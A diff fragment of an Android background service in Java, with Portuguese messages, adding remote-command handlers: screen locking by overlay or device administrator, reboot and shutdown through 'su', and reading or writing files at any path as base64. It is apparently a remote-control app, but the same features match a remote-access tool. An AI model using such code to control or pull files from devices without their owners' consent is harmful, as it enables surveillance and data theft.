+    private String lockTask(JSONObject t) {
+        boolean on = t.optBoolean("on", true);
+        if (on) {
+            boolean ok = LockOverlay.show(getApplicationContext());
+            return ok ? "Ecra bloqueado." : "Nao consegui bloquear. Ligue 'Aparecer por cima' nas definicoes da app.";
+        }
+        LockOverlay.hide(getApplicationContext());
+        return "Ecra desbloqueado.";
+    }
+
+    private String power(String action) {
+        if (action.equals("lock")) {
+            try {
+                DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+                ComponentName cn = new ComponentName(this, AdminReceiver.class);
+                if (dpm.isAdminActive(cn)) {
+                    dpm.lockNow();
+                    return "Ecra bloqueado.";
+                }
+                Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn);
+                i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Ativar bloqueio");
+                i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(i);
+                return "Pede para ativar o administrador no telemovel.";
+            } catch (Exception e) {
+                return "Erro: " + e;
+            }
+        }
+        if (action.equals("restart") || action.equals("shutdown")) {
+            if (action.equals("restart") && Build.VERSION.SDK_INT >= 24) {
+                try {
+                    DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+                    ComponentName cn = new ComponentName(this, AdminReceiver.class);
+                    if (dpm != null && dpm.isAdminActive(cn)) {
+                        dpm.reboot(cn);
+                        return "A reiniciar...";
+                    }
+                } catch (Exception e) {
+                }
+            }
+            try {
+                String cmd = action.equals("restart") ? "reboot" : "reboot -p";
+                Process p = Runtime.getRuntime().exec(new String[]{"su", "-c", cmd});
+                int rc = p.waitFor();
+                return rc == 0 ? ("Acao enviada: " + action) : "Precisa de root para " + action + ".";
+            } catch (Exception e) {
+                return "Precisa de root para " + action + ".";
+            }
+        }
+        return "Acao desconhecida: " + action;
+    }
+
+    private JSONObject download(String path) throws Exception {
+        File f = new File(path);
+        long len = f.length();
+        if (len > 6 * 1024 * 1024) return out("Ficheiro grande demais (max 6 MB).");
+        byte[] b = new byte[(int) len];
+        java.io.FileInputStream in = new java.io.FileInputStream(f);
+        int off = 0;
+        while (off < b.length) {
+            int n = in.read(b, off, b.length - off);
+            if (n < 0) break;
+            off += n;
+        }
+        in.close();
+        JSONObject r = new JSONObject();
+        r.put("name", f.getName());
+        r.put("data", Base64.encodeToString(b, 0, off, Base64.NO_WRAP));
+        r.put("output", "ok");
+        return r;
+    }
+
+    private String upload(String path, String data) {
+        try {
+            File f = new File(path);
+            File parent = f.getParentFile();
+            if (parent != null) parent.mkdirs();
+            byte[] b = Base64.decode(data, Base64.DEFAULT);
+            FileOutputStream os = new FileOutputStream(f);
+            os.write(b);
+            os.close();
+            return "Ficheiro gravado em " + path;
+        } catch (Exception e) {
+            return "Erro upload: " + e;
+        }
+    }
+
+
+    @Override
+    public int onStartCommand(Intent intent, int flags, int startId) {
+        return START_STICKY;
+    }
+
+    @Override
+    public IBinder onBind(Intent intent) { return null; }
+}
